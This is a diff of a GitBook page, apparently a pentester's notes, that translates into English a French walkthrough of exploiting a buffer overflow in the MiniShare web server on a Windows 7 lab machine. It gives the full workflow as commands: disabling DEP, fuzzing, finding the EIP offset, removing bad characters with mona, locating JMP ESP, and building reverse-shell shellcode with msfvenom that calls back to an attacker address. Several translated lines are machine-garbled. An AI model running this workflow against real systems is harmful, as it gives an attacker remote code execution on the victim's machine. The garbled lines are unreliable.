@@ -1,11 +1,14 @@
 ---
+description: >-
+  Offensive security notes for MiniShare, with practical commands, exploitation
+  workflow, validation steps, and pentesting context.
 icon: folder-tree
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -26,28 +29,28 @@ layout:
 
 <summary>Installation de l'environnement Buffer Overflow</summary>
 
-1. Téléchargez la machine [Windows 7 Basic 32 bits](https://lecrabeinfo.net/telecharger/windows-7-edition-familiale-basique-sp1-x86) :
-2. À l'intérieur de la machine, téléchargez le [debugger ](https://www.immunityinc.com/products/debugger/):
-3. Une fois installé, exécutez la commande suivante dans le terminal :
+1. Download the machine [Windows 7 Basic 32 bits](https://lecrabeinfo.net/telecharger/windows-7-edition-familiale-basique-sp1-x86):
+2. Inside the machine, download the [debugger ](https://www.immunityinc.com/products/debugger/):
+3. Once you have installed it, execute the following command in the terminal:
 
 ```bash
 bcdedit.exe /set {current} nx AlwaysOff
 ```
 
-4. Copiez ce [script ](https://www.immunityinc.com/products/debugger/)dans un fichier .py :
-5. Collez le script dans `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
+4. Copy this [script ](https://www.immunityinc.com/products/debugger/) to a.py file:
+5. Paste the script into `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
 6. Finalement on devra installer [MiniShare](https://sourceforge.net/projects/minishare/files/latest/download)
 
 ![](<../../../.gitbook/assets/Pasted image 20231220232456.png>)
 
 </details>
 
-*   Dans le débogueur d'immunité, nous attachons le mini partage :
+* In the immunity debugger we attach the mini share:
 
     <br>
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231220232606.png" alt="" width="563"><figcaption></figcaption></figure>
-* Nous allons maintenant procéder au fuzzing pour trouver le nombre d'octets :
+* We will now proceed with fuzzing to find the number of bytes:
 
 ```python
 #!/usr/bin/python3
@@ -86,7 +89,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231220235400.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Avec la commande suivante, nous créons 1800 octets :
+* With the following command, we have 1800 octets:
 
 ```
 /usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 1800
@@ -94,7 +97,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221190602.png" alt=""><figcaption></figcaption></figure>
 
-* Nous mettons à jour le script comme suit :
+* We are updating the script as follows:
 
 ```python
 #!/usr/bin/python3
@@ -137,20 +140,20 @@ if __name__ == '__main__':
 ```
 
 \
-\- Nous devons copier l'EIP:
+\- We need to copy the EIP:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221191506.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Nous le collons dans le script en ajoutant 0x au début:
+* We paste it into the script by adding 0x at the beginning:
 
 ```
 /usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -q 0x36684335
 ```
 
-*   Il nous indique que cela correspond à 1787 :<br>
+* It tells us that this corresponds to 1787:<br>
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231221191750.png" alt=""><figcaption></figcaption></figure>
-* Voyons maintenant si nous avons la capacité de contrôler l'EIP :<br>
+* Now let's see if we have the ability to control the EIP:<br>
 
 ```python
 #!/usr/bin/python3
@@ -188,11 +191,11 @@ if __name__ == '__main__':
     exploit()
 ```
 
-* Effectivement on réussi à controler l'EIP:
+* We actually managed to control the EIP:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221192457.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Maintenant nous devons trouver les Badchars:
+*Now we need to find the Badchars:
 
 ```python
 #!/usr/bin/python3
@@ -230,12 +233,12 @@ if __name__ == '__main__':
     exploit()
 ```
 
-*   Nous effectuons un suivi en "dump" du système ESP.
+* We carry out “dump” monitoring of the ESP system.
 
     <br>
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231221193020.png" alt="" width="563"><figcaption></figcaption></figure>
-* Avec cette commande, nous créons le fichier bytearray :
+* With this command we create the bytearray file:
 
 ```
 !mona bytearray -cpb '\x00'
@@ -243,7 +246,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221193225.png" alt=""><figcaption></figcaption></figure>
 
-* À partir de ma machine d'attaquant, nous créons un serveur SMB pour nous transférer le fichier :
+* From my attacker machine, we create an SMB server to transfer the file to us:
 
 ```bash
 impacket-smbserver smbFolder $(pwd) -smb2support
@@ -251,7 +254,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221193355.png" alt=""><figcaption></figcaption></figure>
 
-*   Nous le transférons :
+* We transfer it:
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231221193535.png" alt=""><figcaption></figcaption></figure>
 *   Voici le nouveau script :
@@ -300,11 +303,11 @@ impacket-smbserver smbFolder $(pwd) -smb2support
     if __name__ == '__main__':
         exploit()
     ```
-* Nous réenvoyons le contenu du système ESP au "dump" :
+* We send the contents of the ESP system back to the "dump":
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221194132.png" alt=""><figcaption></figcaption></figure>
 
-* Nous effectuons la comparaison :
+* Our effects of the comparison:
 
 ```
 !mona compare -a 0x03C238D0 -f C:\Users\jordan\Desktop\Analysis\bytearray.bin
@@ -312,7 +315,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221194335.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Nous écrasons le fichier sans les caractères indésirables et le retirons de notre script:
+* We overwrite the file without unwanted characters and remove it from our script:
 
 ```bash
 !mona bytearray -cpb '\x00\x0d'
@@ -320,14 +323,14 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221194544.png" alt=""><figcaption></figcaption></figure>
 
-*   Et si nous refaisons une comparaison, il n'y a plus de badchars :
+* And if we do a comparison again, there are no more badchars:
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231221195044.png" alt=""><figcaption></figcaption></figure>
-* Nous utilisons la commande `!mona modules`, nous prenons le "false".
+* We use the `!mona modules` command, we take "false".
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221225145.png" alt=""><figcaption></figcaption></figure>
 
-* Si nous utilisons la commande suivante, dans ce cas, nous obtiendrons une erreur indiquant qu'il n'y a aucun pointeur existant :
+* If we use the following command, in this case we will get an error stating that no pointers exist:
 
 ```
 !mona find -s '\xFF\xE4' -m minishare.exe
@@ -335,7 +338,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221225723.png" alt=""><figcaption></figcaption></figure>
 
-* Nous utilisons cette commande comme alternative et trouvons 44, puis sélectionnons un qui ne contient pas de caractères indésirables :
+* We use this command as an alternative and find 44, then select one that does not contain unwanted characters:
 
 ```
 !mona findwild -s "JMP ESP"
@@ -343,11 +346,11 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221225948.png" alt=""><figcaption></figcaption></figure>
 
-* Nous le collons dans le script dans la variable EIP avec le préfixe "0x" et tout en minuscules :
+* Now the collons in the script in the EIP variable with the prefix "0x" and all in lowercase:
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/Pasted image 20231221230135.png" alt=""><figcaption></figcaption></figure></div>
 
-* Maintenant, nous allons générer le code Shell pour faire la reverse shell :
+* Now let's generate the shell code to do the reverse shell:
 
 ```bash
 msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -e x86/shikata_ga_nai EXITFUNC=thread -f c -b '\x00\x0d' 
@@ -418,6 +421,6 @@ def exploit():
      exploit()
 ```
 
-* Nous écoutons avec rlwrap et obtenons enfin l'accès:
+* We listen with rlwrap and finally get access:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221230651.png" alt=""><figcaption></figcaption></figure>
